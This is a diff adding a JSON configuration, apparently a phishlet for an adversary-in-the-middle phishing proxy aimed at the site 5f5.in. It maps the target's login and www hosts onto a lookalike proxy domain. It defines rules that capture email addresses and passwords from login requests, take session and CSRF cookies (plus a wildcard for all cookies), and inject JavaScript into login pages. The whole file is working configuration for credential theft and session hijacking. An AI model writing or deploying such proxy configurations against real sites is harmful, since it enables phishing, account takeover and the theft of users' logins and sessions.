@@ -1,0 +1,113 @@
+{
+    "name": "5f5.in",
+    "author": "fluxxset",
+    "min_version": "1.0.0",
+    "target_url": "https://5f5.in",
+    "redirect_url": "https://5f5.in",
+
+    "proxy_domain": "xm.in",
+    "proxy_auth": "/xxx/ekfbsejhbesjhfgive",
+
+    
+    "hosts_to_proxy": [
+        {
+            "host": "5f5.in",
+            "orignal_subdomain": "",
+            "proxy_subdomain": "",
+            "autocert": true,
+            "auto_filter": true
+        },
+        {
+            "host": "www.5f5.in",
+            "orignal_subdomain": "www",
+            "proxy_subdomain": "www",
+            "autocert": true,
+            "auto_filter": true
+        },
+        {
+            "host": "login.5f5.in",
+            "orignal_subdomain": "login",
+            "proxy_subdomain": "login1",
+            "autocert": true,
+            "auto_filter": true
+        }
+          
+    ],
+
+    "filters": [
+        {
+            "type": "url",
+            "url": "/login",
+            "method": "GET",
+            "locate": "xxx",
+            "replace": "yyy"
+        },
+        {
+            "type": "url",
+            "url": "*",
+            "method": "GET",
+            "locate": "Fluxxset",
+            "replace": "Changed"
+        }
+    ],
+
+    "auth_urls": [
+        "/login",
+        "/register",
+        "/forgot-password",
+        "/reset-password",
+        "/verify-email",
+        "/resend-verification-email",
+        "/logout",
+        "/dashboard",
+        "/profile"
+    ],
+
+
+
+    "credentials": [
+        {
+            "type": "json",
+            "name": "username",
+            "keyword": "email",
+            "regexp": "true",
+            "regexp_string":"email\":\"([^\"]*)\""
+        },
+        {
+            "type": "post",
+            "name": "password",
+            "keyword": "password",
+            "regexp": "false"
+        }
+    ],
+
+    "cookies": [
+        "sessionid",
+        "csrftoken",
+        "*"
+    ],
+
+
+    "inject_js": [
+        {
+            "host": "5f5.in",
+            "url": "/login",
+            "js_code": "console.log('Hello, world!');"
+        },
+        {
+            "host": "5f5.in",
+            "url": "/xyz",
+            "js_code": "console.log('Hello, world!');"
+        }
+    ],
+
+
+
+    "landing_url":"https://5f5.in/login",
+    "landing_host":"5f5.in"
+
+
+
+
+    
+}
